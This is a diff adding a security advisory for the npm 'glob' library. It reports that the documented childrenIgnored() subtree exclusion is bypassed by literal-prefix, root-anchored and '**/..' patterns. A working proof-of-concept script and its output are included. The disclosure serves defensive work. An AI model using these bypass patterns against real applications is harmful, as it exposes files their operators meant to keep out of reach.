@@ -1,0 +1,147 @@
+Glob: Bypass of childrenIgnored() in GlobWalker.#step() and Processor.processPatterns() for Literal Path Prefixes
+
+### Summary
+
+`GlobWalker.#step()` only calls `#childrenIgnored(target)` on the step's input directory and never checks `childrenIgnored()` on intermediate literal path segments, `root`-anchored starts, `**/..` parents, or `processor.subwalks.targets` returned by `Processor.processPatterns()`. When an application configures a custom `IgnoreLike` enforcing subtree exclusions via `childrenIgnored()` (explicitly documented in `README.md:442-445` and `src/glob.ts:111-116`), any pattern containing a literal prefix (`secret/*`, `secret/**/canary.txt`, `a/secret/sub/*`, `secret/canary.txt`, `a/../secret/*`), a `root`-anchored prefix (`/secret/*`), or `**/..` (`**/../secret/*`, `**/../public.txt`) bypasses the exclusion completely and returns files inside the ignored directory; even built-in string `ignore: 'secret/**'` still executes `readdirSync()` on ignored directories (`secret` and `secret/deep`).
+
+### Details
+
+- **Tested version & commit**: `v15.0.12` (`main` commit `bbe5fd38059728de7b7b581864e0fb7536b38c0e`)
+- **Installation method**: Verified against unmodified published `glob@15.0.12` from npm (whose `src/*.ts` matches `v15.0.12` byte-for-byte; `minimatch@11.0.23`, `path-scurry@4.1.5`) across all three package entrypoints (CJS bundled `glob`, CJS raw `glob/raw`, and ESM bundled `import('glob')`) on Node.js `v20.16.0`
+- **Deployment context**: Verified locally on Linux (`x86_64`) against real filesystem (zero mocks for custom `IgnoreLike` bypasses); affects `glob()`, `globSync()`, `globIterate()`, and `globIterateSync()` whenever untrusted or caller-supplied patterns are evaluated with an `ignore` configuration
+- **Authentication mode & relevant config (secrets redacted)**: N/A (library); tested with `ignore: { childrenIgnored: (p) => p.isNamed('secret') }` (per `README.md:442-445`, `src/glob.ts:111-116`, and `test/custom-ignore.ts:35-53`), `ignore: { childrenIgnored: (p) => p.fullpath() === cwd }`, and built-in string `ignore: 'secret/**'`
+- **Default settings vs. opt-in features**: Requires the opt-in `ignore` option (full match disclosure occurs with custom `IgnoreLike` objects relying on `childrenIgnored()`, which is a documented API contract; built-in string `ignore` still incurs unnecessary `readdir()` calls on ignored directories)
+- **Affected files & symbols**:
+  - `src/walker.ts` — `GlobWalker.#step()` (lines `570–589`)
+  - `src/processor.ts` — `Processor.processPatterns()` (lines `221–314`)
+
+Vulnerable snippet (`src/walker.ts:570-589`):
+```ts
+  #step(sync: boolean): boolean {
+    const target = this.#targets.pop()
+    if (!target) return false
+    const patterns = this.#patterns.pop() as Pattern[]
+    const processor = this.#processors.pop() as Processor
+    const matched = this.#matched.pop()
+    const reads = this.#reads.pop()
+    if (this.#childrenIgnored(target)) return true
+    if (reads) {
+      this.#read(target, patterns, processor, sync)
+      return true
+    }
+    processor.processPatterns(target, patterns)
+    this.#matchAll(processor, sync, matched ? target : undefined)
+    const { targets, patterns: subs } = processor.subwalks
+    for (let i = 0; i < targets.length; i++) {
+      this.#read(targets[i] as Path, subs[i] as Pattern[], processor, sync)
+    }
+    return true
+  }
+```
+
+**Root cause**: During wildcard traversal (`**/*` or `**/secret/canary.txt`), subdirectories are pushed onto `this.#targets`, so the subsequent `#step()` call hits `if (this.#childrenIgnored(target)) return true` at `src/walker.ts:577`. In contrast, `Processor.processPatterns()` (`src/processor.ts:231-310`) resolves `root`, literal path prefixes (`while (typeof (p = pattern.pattern()) === 'string' && (rest = pattern.rest()))`), and `**/..` directly to `t` and adds matches (`this.matches.add`) or subwalk targets (`this.subwalks.add`) without checking `childrenIgnored()`. `GlobWalker.#step()` then invokes `this.#read(targets[i], ...)` directly at `src/walker.ts:586`, and `#shouldRead()` (`src/walker.ts:611-616`) checks only `t.canReaddir()` and `t.depth() < this.maxDepth`. Because `#matchEntry()` and `matchCheckTest()` call `#isIgnored()` rather than `#childrenIgnored()`, a `childrenIgnored()`-only `IgnoreLike` has no fallback guard.
+
+**Suggested fix**: Pass a `childrenIgnored?: (p: Path) => boolean` predicate from `GlobWalker.#step()` into `Processor.processPatterns()`. Check it after resolving `root` (when `rest` exists), before descending past each intermediate literal directory segment (`if (changed && childrenIgnored?.(t))`), before matching a literal child (`p !== '' && p !== '.'`), before adding `subwalks` when `changed` is true, and on `tp` for `**/..` when `rrest` exists (minimal patch saved at `scan-verify/node-glob/poc/01-children-ignored-literal-prefix-bypass.patch`). Compiled with `esbuild` and verified against all vectors above: every bypass and `readdirSync` on `secret/` dropped to `[]` while preserving `secret`, `secret/`, and `public.txt`.
+
+### Proof of concept
+
+**Setup**:
+```bash
+npm install glob@15.0.12
+```
+
+**Reproduction / Exploit**:
+```sh
+#!/usr/bin/env sh
+set -eu
+
+TMP_DIR="$(mktemp -d)"
+trap 'rm -rf "$TMP_DIR"' EXIT
+
+NODE_BIN="${NODE:-$(command -v node)}"
+GLOB_DIR="${GLOB_DIR:-$(pwd)/node_modules}"
+
+NODE_PATH="$GLOB_DIR" TMP_DIR="$TMP_DIR" "$NODE_BIN" -e '
+const fs = require("fs");
+const path = require("path");
+const { glob, globSync, globIterate, globIterateSync } = require("glob");
+
+async function main() {
+  const cwd = process.env.TMP_DIR;
+  fs.mkdirSync(path.join(cwd, "secret", "deep"), { recursive: true });
+  fs.mkdirSync(path.join(cwd, "a", "secret", "sub"), { recursive: true });
+  fs.mkdirSync(path.join(cwd, "work"), { recursive: true });
+  fs.writeFileSync(path.join(cwd, "secret", "canary.txt"), "CANARY_SECRET");
+  fs.writeFileSync(path.join(cwd, "secret", "deep", "canary.txt"), "CANARY_DEEP");
+  fs.writeFileSync(path.join(cwd, "a", "secret", "sub", "canary.txt"), "CANARY_NESTED");
+  fs.writeFileSync(path.join(cwd, "public.txt"), "ok");
+
+  const customIgnore = {
+    childrenIgnored: (p) => p.isNamed("secret"),
+  };
+  const parentIgnore = {
+    childrenIgnored: (p) => p.fullpath() === cwd,
+  };
+
+  console.log("[CONTROL] globSync(\"**/*\", customIgnore):", JSON.stringify(globSync("**/*", { cwd, ignore: customIgnore }).sort()));
+  console.log("[CONTROL] globSync(\"**/secret/canary.txt\", customIgnore):", JSON.stringify(globSync("**/secret/canary.txt", { cwd, ignore: customIgnore }).sort()));
+  console.log("[CONTROL] globSync(\"secret\", customIgnore):", JSON.stringify(globSync("secret", { cwd, ignore: customIgnore }).sort()));
+
+  console.log("[EXPLOIT] globSync(\"secret/*\", customIgnore):", JSON.stringify(globSync("secret/*", { cwd, ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"secret/**/canary.txt\", customIgnore):", JSON.stringify(globSync("secret/**/canary.txt", { cwd, ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"a/secret/sub/*\", customIgnore):", JSON.stringify(globSync("a/secret/sub/*", { cwd, ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"secret/canary.txt\", customIgnore):", JSON.stringify(globSync("secret/canary.txt", { cwd, ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"a/../secret/*\", customIgnore):", JSON.stringify(globSync("a/../secret/*", { cwd, ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"/secret/*\", root=cwd, customIgnore):", JSON.stringify(globSync("/secret/*", { cwd, root: cwd, ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"**/../secret/*\", cwd=work, customIgnore):", JSON.stringify(globSync("**/../secret/*", { cwd: path.join(cwd, "work"), ignore: customIgnore }).sort()));
+  console.log("[EXPLOIT] globSync(\"**/../public.txt\", cwd=work, parentIgnore):", JSON.stringify(globSync("**/../public.txt", { cwd: path.join(cwd, "work"), ignore: parentIgnore }).sort()));
+  console.log("[EXPLOIT] await glob(\"secret/*\", customIgnore):", JSON.stringify((await glob("secret/*", { cwd, ignore: customIgnore })).sort()));
+  console.log("[EXPLOIT] globIterateSync(\"secret/*\", customIgnore):", JSON.stringify([...globIterateSync("secret/*", { cwd, ignore: customIgnore })].sort()));
+  const iterAsync = [];
+  for await (const p of globIterate("secret/*", { cwd, ignore: customIgnore })) iterAsync.push(p);
+  console.log("[EXPLOIT] globIterate(\"secret/*\", customIgnore):", JSON.stringify(iterAsync.sort()));
+
+  for (const pat of ["secret/*", "secret/deep/*"]) {
+    const readdirs = [];
+    const countingFs = {
+      ...fs,
+      readdirSync(p, opts) {
+        readdirs.push(path.relative(cwd, String(p)) || ".");
+        return fs.readdirSync(p, opts);
+      },
+    };
+    const res = globSync(pat, { cwd, ignore: "secret/**", fs: countingFs });
+    console.log(`[EXPLOIT] globSync("${pat}", ignore="secret/**") results:`, JSON.stringify(res), "readdirSync:", JSON.stringify(readdirs));
+  }
+}
+
+main().catch((err) => {
+  console.error(err);
+  process.exit(1);
+});
+'
+```
+
+**Observed output**:
+```text
+[CONTROL] globSync("**/*", customIgnore): ["a","a/secret","public.txt","secret","work"]
+[CONTROL] globSync("**/secret/canary.txt", customIgnore): []
+[CONTROL] globSync("secret", customIgnore): ["secret"]
+[EXPLOIT] globSync("secret/*", customIgnore): ["secret/canary.txt","secret/deep"]
+[EXPLOIT] globSync("secret/**/canary.txt", customIgnore): ["secret/canary.txt","secret/deep/canary.txt"]
+[EXPLOIT] globSync("a/secret/sub/*", customIgnore): ["a/secret/sub/canary.txt"]
+[EXPLOIT] globSync("secret/canary.txt", customIgnore): ["secret/canary.txt"]
+[EXPLOIT] globSync("a/../secret/*", customIgnore): ["secret/canary.txt","secret/deep"]
+[EXPLOIT] globSync("/secret/*", root=cwd, customIgnore): ["/tmp/tmp.RzDDw0rge5/secret/canary.txt","/tmp/tmp.RzDDw0rge5/secret/deep"]
+[EXPLOIT] globSync("**/../secret/*", cwd=work, customIgnore): ["../secret/canary.txt","../secret/deep"]
+[EXPLOIT] globSync("**/../public.txt", cwd=work, parentIgnore): ["../public.txt"]
+[EXPLOIT] await glob("secret/*", customIgnore): ["secret/canary.txt","secret/deep"]
+[EXPLOIT] globIterateSync("secret/*", customIgnore): ["secret/canary.txt","secret/deep"]
+[EXPLOIT] globIterate("secret/*", customIgnore): ["secret/canary.txt","secret/deep"]
+[EXPLOIT] globSync("secret/*", ignore="secret/**") results: [] readdirSync: ["secret"]
+[EXPLOIT] globSync("secret/deep/*", ignore="secret/**") results: [] readdirSync: ["secret/deep"]
+```
+
+### Impact
+
+Any consumer relying on the documented `IgnoreLike.childrenIgnored(path)` hook to exclude sensitive directory subtrees can have that exclusion completely bypassed deterministically whenever a pattern includes a literal directory prefix (`secret/*`, `secret/**/canary.txt`, `a/secret/sub/*`, `secret/canary.txt`, `a/../secret/*`), a `root`-anchored prefix (`/secret/*`), or `**/..` (`**/../secret/*`, `**/../public.txt`). With built-in string `ignore` patterns (e.g., `'secret/**'`), filename matches remain filtered by `#isIgnored()`, but `readdir()` and entry filtering still execute on ignored directories (`secret` and `secret/deep`).
